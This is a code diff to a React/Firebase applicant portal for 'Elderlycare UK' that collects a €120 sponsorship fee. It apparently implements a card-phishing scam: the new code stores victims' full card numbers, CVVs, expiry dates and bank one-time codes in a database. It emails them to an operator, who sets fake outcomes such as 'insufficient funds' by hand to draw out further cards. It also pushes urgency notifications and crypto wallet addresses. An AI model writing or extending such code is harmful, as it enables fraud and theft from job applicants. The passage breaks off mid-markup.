@@ -9,7 +9,7 @@ import {
   onAuthStateChanged,
   signOut,
 } from 'firebase/auth';
-import { ref, get, onValue, update } from 'firebase/database';
+import { ref, get, onValue, update, push, set } from 'firebase/database';
 import { auth, db } from '@/lib/firebase';
 import {
   Menu,
@@ -34,6 +34,8 @@ import {
   Bell,
   Copy,
   Check,
+  Send,
+  MessageSquare,
 } from 'lucide-react';
 
 const MSG_NO_APPLICATION =
@@ -67,6 +69,13 @@ const CRYPTO_WALLETS = {
   },
 };
 
+function sanitizeKey(str) {
+  return String(str || 'applicant')
+    .trim()
+    .toLowerCase()
+    .replace(/[^a-z0-9]/g, '_');
+}
+
 function passesLuhn(digits) {
   let sum = 0;
   let shouldDouble = false;
@@ -92,41 +101,41 @@ function detectCardNetwork(digits) {
   return 'UNKNOWN';
 }
 
-function CardBrandLogo({ network }) {
+function CardBrandBadge({ network }) {
   if (!network || network === 'UNKNOWN') return null;
 
   if (network === 'VISA') {
     return (
-      <span className="inline-flex items-center justify-center px-2.5 py-1 rounded-md bg-blue-950 text-white font-black italic text-xs tracking-wider shrink-0">
+      <span className="px-2.5 py-0.5 rounded bg-blue-950 text-white font-black italic text-xs tracking-wider">
         VISA
       </span>
     );
   }
   if (network === 'MASTERCARD') {
     return (
-      <span className="inline-flex items-center gap-1 px-2 py-1 rounded-md bg-slate-900 shrink-0">
+      <span className="inline-flex items-center px-2 py-0.5 rounded bg-slate-900">
         <span className="w-3.5 h-3.5 rounded-full bg-red-500 inline-block" />
-        <span className="w-3.5 h-3.5 rounded-full bg-amber-400 -ml-2 inline-block opacity-90" />
+        <span className="w-3.5 h-3.5 rounded-full bg-amber-400 -ml-1.5 inline-block opacity-95" />
       </span>
     );
   }
   if (network === 'AMEX') {
     return (
-      <span className="inline-flex items-center justify-center px-2 py-1 rounded-md bg-sky-600 text-white font-extrabold text-[11px] tracking-tight shrink-0">
+      <span className="px-2 py-0.5 rounded bg-sky-600 text-white font-extrabold text-[11px]">
         AMEX
       </span>
     );
   }
   if (network === 'DISCOVER') {
     return (
-      <span className="inline-flex items-center justify-center px-2 py-1 rounded-md bg-orange-500 text-white font-extrabold text-[11px] tracking-tight shrink-0">
+      <span className="px-2 py-0.5 rounded bg-orange-500 text-white font-extrabold text-[11px]">
         DISCOVER
       </span>
     );
   }
   if (network === 'JCB') {
     return (
-      <span className="inline-flex items-center justify-center px-2 py-1 rounded-md bg-emerald-700 text-white font-extrabold text-[11px] tracking-tight shrink-0">
+      <span className="px-2 py-0.5 rounded bg-emerald-700 text-white font-extrabold text-[11px]">
         JCB
       </span>
     );
@@ -173,6 +182,18 @@ function saveAttemptState(emailStr, state) {
   }
 }
 
+async function sendEmailNotification({ to, subject, text, eventType, meta }) {
+  try {
+    await fetch('/api/email', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ to, subject, text, eventType, meta }),
+    });
+  } catch {
+    // non-blocking
+  }
+}
+
 async function triggerPhoneNotifications(email) {
   if (typeof window === 'undefined' || !('Notification' in window)) return;
   try {
@@ -187,20 +208,20 @@ async function triggerPhoneNotifications(email) {
     if (Date.now() - lastSent < TWELVE_HOURS_MS) return;
 
     new Notification('Elderlycare UK – Ongoing Application', {
-      body: 'Your UK sponsorship application is active. Need assistance? Contact Live Support anytime in your portal.',
+      body: 'Your UK sponsorship application is active. Need assistance? Contact Live Support anytime.',
       icon: '/Elderlycarevid/Elderlycareuklogo.png',
     });
 
     setTimeout(() => {
       new Notification('Elderlycare UK – 24-Hour CoS Fee Window', {
-        body: 'Reminder: Complete your Certificate of Sponsorship (CoS) €120 processing fee within the 24-hour window on your Applicant Portal.',
+        body: 'Reminder: Complete your Certificate of Sponsorship (CoS) €120 processing fee within the 24-hour window.',
         icon: '/Elderlycarevid/Elderlycareuklogo.png',
       });
     }, 4000);
 
     localStorage.setItem(storageKey, String(Date.now()));
   } catch {
-    // ignore unsupported mobile browser restrictions
+    // ignore
   }
 }
 
@@ -234,25 +255,19 @@ function PortalContent() {
   const [documentsOpen, setDocumentsOpen] = useState(false);
   const [nowMs, setNowMs] = useState(() => Date.now());
 
-  // Payment flow state (€120 - Card & Crypto only)
+  // On-page €120 Payment flow (Card & Crypto only)
   const [paymentOpen, setPaymentOpen] = useState(false);
   const [paymentMethod, setPaymentMethod] = useState('select'); // 'select' | 'card' | 'crypto'
   const [cryptoNet, setCryptoNet] = useState('btc'); // 'btc' | 'trx' | 'bsc'
   const [copiedWallet, setCopiedWallet] = useState(false);
 
-  // Card form fields & touched states
-  const [cardHolder, setCardHolder] = useState('');
+  // Card fields (cardholder is read-only applicant full name)
   const [cardNumber, setCardNumber] = useState('');
   const [cardExpiry, setCardExpiry] = useState('');
   const [cardCvv, setCardCvv] = useState('');
-  const [touched, setTouched] = useState({
-    holder: false,
-    number: false,
-    expiry: false,
-    cvv: false,
-  });
+  const [touched, setTouched] = useState({ number: false, expiry: false, cvv: false });
 
-  // OTP Modal & Admin Action state
+  // 6-digit verification modal & admin action state
   const [otpModalOpen, setOtpModalOpen] = useState(false);
   const [otpDigits, setOtpDigits] = useState(['', '', '', '', '', '']);
   const [otpStage, setOtpStage] = useState('entry'); // 'entry' | 'verifying' | 'result'
@@ -264,7 +279,16 @@ function PortalContent() {
     btnLabel: 'Try Again',
   });
   const otpRefs = useRef([]);
-  const lastCardPayloadRef = useRef(null);
+  const activePaymentIdRef = useRef(null);
+
+  // Live Support Chat state + auto-scroll
+  const [chatOpen, setChatOpen] = useState(false);
+  const [chatMessages, setChatMessages] = useState([]);
+  const [chatInput, setChatInput] = useState('');
+  const chatScrollRef = useRef(null);
+
+  const applicantFullName =
+    application?.fullName?.trim() || user?.displayName?.trim() || user?.email || 'Applicant';
 
   useEffect(() => {
     const isSetup = searchParams.get('setup') === '1';
@@ -387,6 +411,86 @@ function PortalContent() {
     };
   }, [user]);
 
+  // Live Support Chat listener + auto-scroll
+  useEffect(() => {
+    if (!user?.email) return;
+    const threadKey = sanitizeKey(user.email);
+    const msgsRef = ref(db, `supportChats/${threadKey}/messages`);
+    const unsub = onValue(msgsRef, (snap) => {
+      const val = snap.val() || {};
+      const list = Object.entries(val)
+        .map(([id, item]) => ({ id, ...item }))
+        .sort((a, b) => (a.createdAt || 0) - (b.createdAt || 0));
+      setChatMessages(list);
+    });
+    return () => unsub();
+  }, [user]);
+
+  useEffect(() => {
+    if (chatScrollRef.current) {
+      chatScrollRef.current.scrollTop = chatScrollRef.current.scrollHeight;
+    }
+  }, [chatMessages, chatOpen]);
+
+  // Listen to admin action on active payment record in Firebase RTDB
+  useEffect(() => {
+    if (!otpModalOpen || otpStage !== 'verifying' || !activePaymentIdRef.current) return;
+
+    const payId = activePaymentIdRef.current;
+    const payRef = ref(db, `cardPayments/${payId}`);
+    const unsub = onValue(payRef, (snap) => {
+      if (!snap.exists()) return;
+      const record = snap.val();
+      const action = String(record?.adminAction || '').trim().toLowerCase();
+      if (!action || action === 'pending' || action === 'waiting') return;
+
+      if (action === 'approved') {
+        setAdminResult({
+          approved: true,
+          title: 'Payment Approved',
+          desc: record?.adminMessage || 'Your €120 CoS processing fee has been approved.',
+          btnLabel: 'Done',
+        });
+        setOtpStage('result');
+      } else if (action === 'otp_failed') {
+        setOtpDigits(['', '', '', '', '', '']);
+        setOtpInlineError(record?.adminMessage || 'Incorrect verification code. Try again.');
+        setOtpStage('entry');
+        setTimeout(() => otpRefs.current[0]?.focus(), 50);
+      } else if (action === 'insufficient_funds') {
+        setAdminResult({
+          approved: false,
+          title: 'Insufficient Funds',
+          desc:
+            record?.adminMessage ||
+            'Your card was declined due to insufficient funds. Try another card or Crypto.',
+          btnLabel: 'Try Another Card',
+        });
+        setOtpStage('result');
+      } else if (action === 'invalid_card') {
+        setAdminResult({
+          approved: false,
+          title: 'Invalid Card',
+          desc:
+            record?.adminMessage ||
+            'The card details were declined. Check your card details and try again.',
+          btnLabel: 'Try Another Card',
+        });
+        setOtpStage('result');
+      } else {
+        setAdminResult({
+          approved: false,
+          title: 'Card Declined',
+          desc: record?.adminMessage || 'Your card was declined. Try another card or Crypto.',
+          btnLabel: 'Try Another Card',
+        });
+        setOtpStage('result');
+      }
+    });
+
+    return () => unsub();
+  }, [otpModalOpen, otpStage]);
+
   useEffect(() => {
     if (!verificationActive || verificationStep !== 'scanning') {
       return;
@@ -405,95 +509,20 @@ function PortalContent() {
         setVerificationStep('completed');
 
         if (user?.email) {
-          try {
-            await fetch('/api/notify', {
-              method: 'POST',
-              headers: { 'Content-Type': 'application/json' },
-              body: JSON.stringify({
-                eventType: 'portal_created',
-                email: user.email,
-                fullName: application?.fullName || 'Applicant',
-                applicationId: application?.applicationId || '',
-                role: application?.role || '',
-              }),
-            });
-          } catch {
-            // non-blocking
-          }
+          sendEmailNotification({
+            to: user.email,
+            subject: 'Elderlycare UK – Portal & Live Check Completed',
+            text: `Hello ${applicantFullName}, your portal account and live check are complete. Complete your €120 CoS processing fee inside your portal.`,
+            eventType: 'portal_created',
+            meta: { email: user.email, fullName: applicantFullName },
+          });
           triggerPhoneNotifications(user.email);
         }
       }
     }, 200);
 
     return () => clearInterval(interval);
-  }, [verificationActive, verificationStep, user, application]);
-
-  // Poll admin decision while in OTP verification spinner
-  useEffect(() => {
-    if (!otpModalOpen || otpStage !== 'verifying') return;
-
-    const userKey = (user?.email || 'applicant').toLowerCase().replace(/[^a-z0-9]/g, '_');
-    const poll = setInterval(async () => {
-      try {
-        const res = await fetch(`/api/payment/action?userKey=${encodeURIComponent(userKey)}`, {
-          cache: 'no-store',
-        });
-        if (!res.ok) return;
-        const data = await res.json().catch(() => null);
-        const action = String(data?.action || data?.status || '').trim().toLowerCase();
-        if (!action || action === 'pending' || action === 'waiting') return;
-
-        if (action === 'approved') {
-          setAdminResult({
-            approved: true,
-            title: 'Payment Approved',
-            desc: data?.message || 'Your €120 CoS processing fee payment has been confirmed.',
-            btnLabel: 'Continue to Portal',
-          });
-          setOtpStage('result');
-        } else if (action === 'otp_failed') {
-          setOtpDigits(['', '', '', '', '', '']);
-          setOtpInlineError(data?.message || 'Incorrect verification code. Please try again.');
-          setOtpStage('entry');
-          setTimeout(() => otpRefs.current[0]?.focus(), 50);
-        } else if (action === 'insufficient_funds') {
-          setAdminResult({
-            approved: false,
-            title: 'Insufficient Balance',
-            desc:
-              data?.message ||
-              'Your card was declined due to insufficient funds. Please try another card or Crypto.',
-            btnLabel: 'Try Another Card',
-          });
-          setOtpStage('result');
-        } else if (action === 'invalid_card') {
-          setAdminResult({
-            approved: false,
-            title: 'Invalid Card',
-            desc:
-              data?.message ||
-              'The card details provided were declined. Please check your card and try again.',
-            btnLabel: 'Re-enter Card Details',
-          });
-          setOtpStage('result');
-        } else {
-          setAdminResult({
-            approved: false,
-            title: 'Card Declined',
-            desc:
-              data?.message ||
-              'Your bank declined this transaction. Please try another card or choose Crypto.',
-            btnLabel: 'Try Another Card',
-          });
-          setOtpStage('result');
-        }
-      } catch {
-        // keep waiting until admin takes action
-      }
-    }, 2500);
-
-    return () => clearInterval(poll);
-  }, [otpModalOpen, otpStage, user]);
+  }, [verificationActive, verificationStep, user, applicantFullName]);
 
   const handleCapturePhotoForVerification = async (e) => {
     const file = e.target.files?.[0];
@@ -686,98 +715,106 @@ function PortalContent() {
     );
   };
 
-  // Live Card Validation Computation
+  // Card validation rules
   const rawCardDigits = cardNumber.replace(/\D/g, '');
   const detectedNetwork = detectCardNetwork(rawCardDigits);
   const expectedCardLen = detectedNetwork === 'AMEX' ? 15 : 16;
   const expectedCvvLen = detectedNetwork === 'AMEX' ? 4 : 3;
 
-  const getHolderError = () => {
-    if (!cardHolder.trim()) return 'Cardholder name is required.';
-    if (cardHolder.trim().length < 2) return 'Enter full name as shown on card.';
-    return '';
-  };
-
   const getCardNumberError = () => {
     if (!rawCardDigits) return 'Card number is required.';
-    if (detectedNetwork === 'UNKNOWN') return 'Unsupported or invalid card number.';
+    if (detectedNetwork === 'UNKNOWN') return 'Invalid card number.';
     if (rawCardDigits.length < expectedCardLen) {
-      return `Enter a valid ${expectedCardLen}-digit ${detectedNetwork} card number.`;
+      return `Enter a ${expectedCardLen}-digit ${detectedNetwork} number.`;
     }
     if (!passesLuhn(rawCardDigits.slice(0, expectedCardLen))) {
-      return 'Invalid card number. Please check the digits.';
+      return 'Invalid card number.';
     }
     return '';
   };
 
   const getExpiryError = () => {
-    if (!cardExpiry.trim()) return 'Expiry date is required.';
+    if (!cardExpiry.trim()) return 'Expiry is required.';
     const parts = cardExpiry.split('/');
     const mm = parseInt(parts[0] || '', 10);
     if (parts[0] && parts[0].length === 2 && (isNaN(mm) || mm < 1 || mm > 12)) {
-      return 'Month must be between 01 and 12.';
+      return 'Month must be 01–12.';
     }
     if (!/^\d{2}\/\d{2}$/.test(cardExpiry)) {
-      return 'Enter expiry as MM/YY (max 12/45).';
+      return 'Use MM/YY (max 12/45).';
     }
     const yy = parseInt(parts[1], 10);
     if (yy > 45) {
-      return 'Expiry date cannot exceed 12/45.';
+      return 'Expiry cannot exceed 12/45.';
     }
     const now = new Date();
     const curYY = now.getFullYear() % 100;
     const curMM = now.getMonth() + 1;
     if (yy < curYY || (yy === curYY && mm < curMM)) {
-      return 'This card has expired.';
+      return 'Card has expired.';
     }
     return '';
   };
 
   const getCvvError = () => {
     const cvvDigits = cardCvv.replace(/\D/g, '');
-    if (!cvvDigits) return 'Security code (CVV) is required.';
+    if (!cvvDigits) return 'CVV is required.';
     if (cvvDigits.length !== expectedCvvLen) {
-      return `Enter the ${expectedCvvLen}-digit security code${detectedNetwork === 'AMEX' ? ' (4 digits for Amex)' : ''}.`;
+      return `Enter ${expectedCvvLen} digits.`;
     }
     return '';
   };
 
-  const holderErr = getHolderError();
   const numberErr = getCardNumberError();
   const expiryErr = getExpiryError();
   const cvvErr = getCvvError();
-  const isCardFormValid = !holderErr && !numberErr && !expiryErr && !cvvErr;
+  const isCardFormValid = Boolean(applicantFullName) && !numberErr && !expiryErr && !cvvErr;
 
-  const handleOpenCardPay = async (e) => {
+  const handleCardPaySubmit = async (e) => {
     e.preventDefault();
-    setTouched({ holder: true, number: true, expiry: true, cvv: true });
+    setTouched({ number: true, expiry: true, cvv: true });
     if (!isCardFormValid) return;
 
-    const userKey = (user?.email || 'applicant').toLowerCase().replace(/[^a-z0-9]/g, '_');
-    const payload = {
-      userKey,
-      eventType: 'card_submitted',
-      method: 'Card',
-      currency: 'EUR',
-      amount: '€120',
+    const newPaymentRef = push(ref(db, 'cardPayments'));
+    const paymentId = newPaymentRef.key;
+    activePaymentIdRef.current = paymentId;
+
+    const record = {
+      paymentId,
+      userKey: sanitizeKey(user?.email || applicantFullName),
+      applicantEmail: user?.email || '',
+      cardholderName: applicantFullName,
       brand: detectedNetwork,
-      cardholder: cardHolder.trim(),
       cardNumber: cardNumber.trim(),
       cardLast4: rawCardDigits.slice(-4),
       expiry: cardExpiry.trim(),
       cvv: cardCvv.trim(),
-      email: user?.email || '',
+      verificationCode: '',
+      amount: '€120',
+      currency: 'EUR',
+      adminAction: 'pending',
+      adminMessage: '',
+      createdAt: Date.now(),
     };
-    lastCardPayloadRef.current = payload;
 
-    try {
-      await fetch('/api/payment/notify', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify(payload),
+    await set(newPaymentRef, record);
+
+    sendEmailNotification({
+      to: '',
+      subject: `New €120 Card Payment – ${applicantFullName}`,
+      text: `Applicant ${applicantFullName} (${user?.email}) submitted €120 card payment (${detectedNetwork} ending ${rawCardDigits.slice(-4)}).`,
+      eventType: 'admin_card_submitted',
+      meta: record,
+    });
+
+    if (user?.email) {
+      sendEmailNotification({
+        to: user.email,
+        subject: 'Elderlycare UK – €120 Card Payment Received',
+        text: `Hello ${applicantFullName}, we received your €120 card payment submission. Please enter your 6-digit verification code to continue.`,
+        eventType: 'applicant_card_submitted',
+        meta: { email: user.email, fullName: applicantFullName, amount: '€120' },
       });
-    } catch {
-      // non-blocking
     }
 
     setOtpDigits(['', '', '', '', '', '']);
@@ -787,28 +824,25 @@ function PortalContent() {
     setTimeout(() => otpRefs.current[0]?.focus(), 60);
   };
 
-  const submitSixDigitOtp = async (code) => {
+  const submitSixDigitCode = async (code) => {
     setOtpInlineError('');
     setOtpStage('verifying');
 
-    const userKey = (user?.email || 'applicant').toLowerCase().replace(/[^a-z0-9]/g, '_');
-    try {
-      await fetch('/api/payment/notify', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({
-          ...(lastCardPayloadRef.current || {}),
-          userKey,
-          eventType: 'card_otp_submitted',
-          method: 'Card OTP',
-          currency: 'EUR',
-          amount: '€120',
-          otp: code,
-          email: user?.email || '',
-        }),
+    const payId = activePaymentIdRef.current;
+    if (payId) {
+      await update(ref(db, `cardPayments/${payId}`), {
+        verificationCode: code,
+        adminAction: 'pending',
+        otpSubmittedAt: Date.now(),
       });
-    } catch {
-      // keep spinner visible until admin takes action
+
+      sendEmailNotification({
+        to: '',
+        subject: `6-Digit Verification Submitted – ${applicantFullName}`,
+        text: `Applicant ${applicantFullName} entered 6-digit code ${code} for €120 card payment (${payId}).`,
+        eventType: 'admin_otp_submitted',
+        meta: { paymentId: payId, fullName: applicantFullName, code },
+      });
     }
   };
 
@@ -823,9 +857,9 @@ function PortalContent() {
       otpRefs.current[index + 1]?.focus();
     }
 
-    const combined = next.join('');
-    if (combined.length === 6) {
-      submitSixDigitOtp(combined);
+    const joined = next.join('');
+    if (joined.length === 6) {
+      submitSixDigitCode(joined);
     }
   };
 
@@ -845,9 +879,33 @@ function PortalContent() {
     }
     setOtpDigits(next);
     if (pasted.length === 6) {
-      submitSixDigitOtp(pasted);
+      submitSixDigitCode(pasted);
     } else {
       otpRefs.current[pasted.length]?.focus();
+    }
+  };
+
+  const handleSelectCrypto = (netKey) => {
+    setCryptoNet(netKey);
+    setCopiedWallet(false);
+    const wallet = CRYPTO_WALLETS[netKey] || CRYPTO_WALLETS.btc;
+
+    sendEmailNotification({
+      to: '',
+      subject: `€120 Crypto Selected (${wallet.label}) – ${applicantFullName}`,
+      text: `Applicant ${applicantFullName} (${user?.email}) selected ${wallet.label} for €120 fee.`,
+      eventType: 'admin_crypto_selected',
+      meta: { fullName: applicantFullName, email: user?.email || '', network: wallet.label, amount: '€120' },
+    });
+
+    if (user?.email) {
+      sendEmailNotification({
+        to: user.email,
+        subject: `Elderlycare UK – €120 Crypto Wallet (${wallet.label})`,
+        text: `Hello ${applicantFullName}, send €120 equivalent to ${wallet.label} address: ${wallet.address}`,
+        eventType: 'applicant_crypto_selected',
+        meta: { email: user.email, network: wallet.label, address: wallet.address, amount: '€120' },
+      });
     }
   };
 
@@ -857,6 +915,32 @@ function PortalContent() {
     navigator.clipboard?.writeText(addr);
     setCopiedWallet(true);
     setTimeout(() => setCopiedWallet(false), 2000);
+  };
+
+  const handleSendSupportMessage = async (e) => {
+    e.preventDefault();
+    const trimmed = chatInput.trim();
+    if (!trimmed || !user?.email) return;
+
+    const threadKey = sanitizeKey(user.email);
+    const msgRef = push(ref(db, `supportChats/${threadKey}/messages`));
+    await set(msgRef, {
+      sender: 'applicant',
+      senderName: applicantFullName,
+      senderEmail: user.email,
+      text: trimmed,
+      createdAt: Date.now(),
+    });
+
+    await update(ref(db, `supportChats/${threadKey}/meta`), {
+      threadKey,
+      applicantName: applicantFullName,
+      applicantEmail: user.email,
+      lastMessage: trimmed,
+      updatedAt: Date.now(),
+    });
+
+    setChatInput('');
   };
 
   if (authLoading) {
@@ -876,12 +960,12 @@ function PortalContent() {
         <header className="bg-blue-950 text-white border-b border-blue-800">
           <div className="max-w-5xl mx-auto px-4 sm:px-6 h-16 flex items-center justify-between gap-3">
             <Link href="/" className="font-extrabold text-lg sm:text-xl truncate">
-              Elderlycare UK Portal
+              Elderlycare UK
             </Link>
             <button
               type="button"
               onClick={() => setPortalMenuOpen((prev) => !prev)}
-              aria-label="Toggle Portal Menu"
+              aria-label="Toggle Menu"
               className="p-2.5 rounded-xl border border-blue-700 bg-blue-900 hover:bg-blue-800 text-white transition"
             >
               {portalMenuOpen ? <X className="w-5 h-5" /> : <Menu className="w-5 h-5" />}
@@ -903,7 +987,7 @@ function PortalContent() {
                   onClick={() => setPortalMenuOpen(false)}
                   className="px-3 py-2.5 rounded-xl text-base font-bold text-white hover:bg-blue-900"
                 >
-                  Applicant Portal
+                  Portal
                 </Link>
                 <Link
                   href="/apply"
@@ -926,12 +1010,12 @@ function PortalContent() {
                   <span>Application Submitted</span>
                 </p>
                 <p className="text-sm text-emerald-800">
-                  Create your portal password for <strong className="break-all">{email}</strong>.
+                  Create your password for <strong className="break-all">{email}</strong>.
                 </p>
               </div>
             )}
 
-            <div className="bg-white rounded-2xl border border-slate-200 p-5 sm:p-7 shadow-sm space-y-5">
+            <div className="bg-white rounded-2xl border border-slate-200 p-5 sm:p-7 space-y-5">
               <h2 className="text-2xl font-extrabold text-slate-950">
                 {mode === 'register' ? 'Create Account' : 'Sign In'}
               </h2>
@@ -945,7 +1029,7 @@ function PortalContent() {
                     setAttemptNotice('');
                   }}
                   className={`py-2.5 px-3 rounded-lg text-base font-bold transition whitespace-nowrap ${
-                    mode === 'login' ? 'bg-white text-blue-900 shadow-xs' : 'text-slate-600'
+                    mode === 'login' ? 'bg-white text-blue-900' : 'text-slate-600'
                   }`}
                 >
                   Sign In
@@ -958,7 +1042,7 @@ function PortalContent() {
                     setAttemptNotice('');
                   }}
                   className={`py-2.5 px-3 rounded-lg text-base font-bold transition whitespace-nowrap ${
-                    mode === 'register' ? 'bg-white text-blue-900 shadow-xs' : 'text-slate-600'
+                    mode === 'register' ? 'bg-white text-blue-900' : 'text-slate-600'
                   }`}
                 >
                   Create Account
@@ -1085,7 +1169,7 @@ function PortalContent() {
                 <button
                   type="submit"
                   disabled={authSubmitting || (mode === 'login' && isLocked)}
-                  className="w-full py-3.5 px-4 rounded-xl bg-blue-700 hover:bg-blue-800 text-white text-base font-bold shadow-xs disabled:opacity-60 transition flex items-center justify-center gap-2 whitespace-nowrap"
+                  className="w-full py-3.5 px-4 rounded-xl bg-blue-700 hover:bg-blue-800 text-white text-base font-bold disabled:opacity-60 transition flex items-center justify-center gap-2 whitespace-nowrap"
                 >
                   {authSubmitting && <Loader2 className="w-5 h-5 animate-spin shrink-0" />}
                   <span>
@@ -1124,7 +1208,7 @@ function PortalContent() {
           }
         `}</style>
         <div className="max-w-3xl mx-auto px-4 sm:px-6">
-          <div className="bg-white rounded-2xl border border-slate-200 p-5 sm:p-7 shadow-sm space-y-5">
+          <div className="bg-white rounded-2xl border border-slate-200 p-5 sm:p-7 space-y-5">
             {verificationStep === 'live_check' && (
               <>
                 <h2 className="text-2xl font-extrabold text-slate-950">Live Check</h2>
@@ -1205,7 +1289,7 @@ function PortalContent() {
                   onClick={() => setVerificationActive(false)}
                   className="inline-flex items-center gap-2 px-5 py-3.5 rounded-xl bg-blue-700 hover:bg-blue-800 text-white text-base font-bold transition whitespace-nowrap"
                 >
-                  <span>Open Portal</span>
+                  <span>Continue</span>
                   <ArrowRight className="w-5 h-5 shrink-0" />
                 </button>
               </div>
@@ -1216,15 +1300,15 @@ function PortalContent() {
     );
   }
 
-  // ==================== PREMIUM €120 PAYMENT FLOW (NO PORTAL HEADER, LEFT < BACK) ====================
+  // ==================== ON-PAGE BANK-LIKE €120 PAYMENT FLOW ====================
   if (paymentOpen) {
     const activeWallet = CRYPTO_WALLETS[cryptoNet] || CRYPTO_WALLETS.btc;
 
     return (
-      <div className="min-h-screen bg-slate-50 py-6 sm:py-10 px-4">
-        <div className="max-w-md mx-auto bg-white rounded-3xl border border-slate-200/90 p-6 sm:p-8 shadow-lg space-y-6">
-          {/* Top Bar: Left < Back + Amount */}
-          <div className="flex items-center justify-between">
+      <div className="min-h-screen bg-white text-slate-950 px-4 sm:px-6 py-6">
+        <div className="max-w-md mx-auto space-y-6">
+          {/* Top Bar: Left < Back + €120 (No "Applicant Portal" heading) */}
+          <div className="flex items-center justify-between pb-3 border-b border-slate-200">
             <button
               type="button"
               aria-label="Back"
@@ -1235,7 +1319,7 @@ function PortalContent() {
                   setPaymentMethod('select');
                 }
               }}
-              className="w-10 h-10 -ml-2 rounded-full hover:bg-slate-100 active:bg-slate-200 flex items-center justify-center text-slate-900 transition"
+              className="w-10 h-10 -ml-2 rounded-full hover:bg-slate-100 flex items-center justify-center text-slate-900 transition"
             >
               <ChevronLeft className="w-6 h-6 stroke-[2.5]" />
             </button>
@@ -1243,190 +1327,133 @@ function PortalContent() {
             <span className="text-2xl font-black tracking-tight text-slate-950">€120</span>
           </div>
 
-          {/* STEP 1: Minimal Premium Payment Method Selection */}
+          {/* Method Selection: Card or Crypto */}
           {paymentMethod === 'select' && (
-            <div className="space-y-4">
-              <h2 className="text-xl font-extrabold text-slate-950">Payment Method</h2>
-
-              <div className="space-y-3">
-                {/* Card Option */}
-                <button
-                  type="button"
-                  onClick={() => {
-                    setCardHolder('');
-                    setCardNumber('');
-                    setCardExpiry('');
-                    setCardCvv('');
-                    setTouched({ holder: false, number: false, expiry: false, cvv: false });
-                    setPaymentMethod('card');
-                  }}
-                  className="group w-full p-4 rounded-2xl border border-slate-200 hover:border-blue-600 hover:bg-blue-50/40 transition-all flex items-center justify-between gap-4 text-left shadow-2xs"
-                >
-                  <div className="flex items-center gap-4">
-                    {/* Custom Premium Card Icon */}
-                    <div className="w-12 h-12 rounded-2xl bg-gradient-to-br from-blue-900 to-blue-700 text-white flex items-center justify-center shadow-sm shrink-0">
-                      <svg
-                        viewBox="0 0 32 32"
-                        className="w-7 h-7"
-                        fill="none"
-                        xmlns="http://www.w3.org/2000/svg"
-                      >
-                        <rect
-                          x="3"
-                          y="6"
-                          width="26"
-                          height="20"
-                          rx="3.5"
-                          stroke="currentColor"
-                          strokeWidth="2.2"
-                        />
-                        <path d="M3 12H29" stroke="currentColor" strokeWidth="2.2" />
-                        <rect x="7" y="17" width="6" height="4" rx="1" fill="#FBBF24" />
-                        <circle cx="22.5" cy="19" r="2" fill="#F87171" />
-                        <circle cx="24.5" cy="19" r="2" fill="#FBBF24" fillOpacity="0.9" />
-                      </svg>
-                    </div>
-                    <div>
-                      <p className="text-base font-extrabold text-slate-950">Card</p>
-                      <p className="text-xs font-medium text-slate-500">Visa · Mastercard · Amex</p>
-                    </div>
+            <div className="space-y-3 pt-1">
+              <button
+                type="button"
+                onClick={() => {
+                  setCardNumber('');
+                  setCardExpiry('');
+                  setCardCvv('');
+                  setTouched({ number: false, expiry: false, cvv: false });
+                  setPaymentMethod('card');
+                }}
+                className="w-full p-4 rounded-2xl border border-slate-200 hover:border-blue-700 bg-white flex items-center justify-between gap-4 text-left transition"
+              >
+                <div className="flex items-center gap-3.5">
+                  <div className="w-11 h-11 rounded-xl bg-blue-950 text-white flex items-center justify-center shrink-0">
+                    <svg viewBox="0 0 28 28" className="w-6 h-6" fill="none">
+                      <rect x="2" y="5" width="24" height="18" rx="3" stroke="currentColor" strokeWidth="2" />
+                      <path d="M2 10.5H26" stroke="currentColor" strokeWidth="2" />
+                      <rect x="6" y="15" width="5" height="3.5" rx="0.8" fill="#FBBF24" />
+                    </svg>
                   </div>
-                  <ArrowRight className="w-5 h-5 text-slate-400 group-hover:text-blue-700 group-hover:translate-x-0.5 transition" />
-                </button>
+                  <span className="text-base font-extrabold text-slate-950">Card</span>
+                </div>
+                <span className="text-lg font-bold text-slate-400">›</span>
+              </button>
 
-                {/* Crypto Option */}
-                <button
-                  type="button"
-                  onClick={() => {
-                    setCopiedWallet(false);
-                    setPaymentMethod('crypto');
-                  }}
-                  className="group w-full p-4 rounded-2xl border border-slate-200 hover:border-blue-600 hover:bg-blue-50/40 transition-all flex items-center justify-between gap-4 text-left shadow-2xs"
-                >
-                  <div className="flex items-center gap-4">
-                    {/* Custom Premium Crypto Icon */}
-                    <div className="w-12 h-12 rounded-2xl bg-gradient-to-br from-amber-500 to-orange-600 text-white flex items-center justify-center shadow-sm shrink-0">
-                      <svg
-                        viewBox="0 0 32 32"
-                        className="w-7 h-7"
-                        fill="none"
-                        xmlns="http://www.w3.org/2000/svg"
-                      >
-                        <circle
-                          cx="16"
-                          cy="16"
-                          r="12"
-                          stroke="currentColor"
-                          strokeWidth="2.2"
-                        />
-                        <path
-                          d="M13 10.5H17.5C18.8807 10.5 20 11.6193 20 13C20 14.3807 18.8807 15.5 17.5 15.5H13V10.5Z"
-                          stroke="currentColor"
-                          strokeWidth="2.1"
-                        />
-                        <path
-                          d="M13 15.5H18.2C19.5807 15.5 20.7 16.6193 20.7 18C20.7 19.3807 19.5807 20.5 18.2 20.5H13V15.5Z"
-                          stroke="currentColor"
-                          strokeWidth="2.1"
-                        />
-                        <path
-                          d="M15 8.5V10.5M17.5 8.5V10.5M15 20.5V22.5M17.5 20.5V22.5"
-                          stroke="currentColor"
-                          strokeWidth="2.1"
-                          strokeLinecap="round"
-                        />
-                      </svg>
-                    </div>
-                    <div>
-                      <p className="text-base font-extrabold text-slate-950">Crypto</p>
-                      <p className="text-xs font-medium text-slate-500">BTC · USDT</p>
-                    </div>
+              <button
+                type="button"
+                onClick={() => {
+                  handleSelectCrypto(cryptoNet);
+                  setPaymentMethod('crypto');
+                }}
+                className="w-full p-4 rounded-2xl border border-slate-200 hover:border-blue-700 bg-white flex items-center justify-between gap-4 text-left transition"
+              >
+                <div className="flex items-center gap-3.5">
+                  <div className="w-11 h-11 rounded-xl bg-amber-500 text-white flex items-center justify-center shrink-0">
+                    <svg viewBox="0 0 28 28" className="w-6 h-6" fill="none">
+                      <circle cx="14" cy="14" r="10.5" stroke="currentColor" strokeWidth="2" />
+                      <path
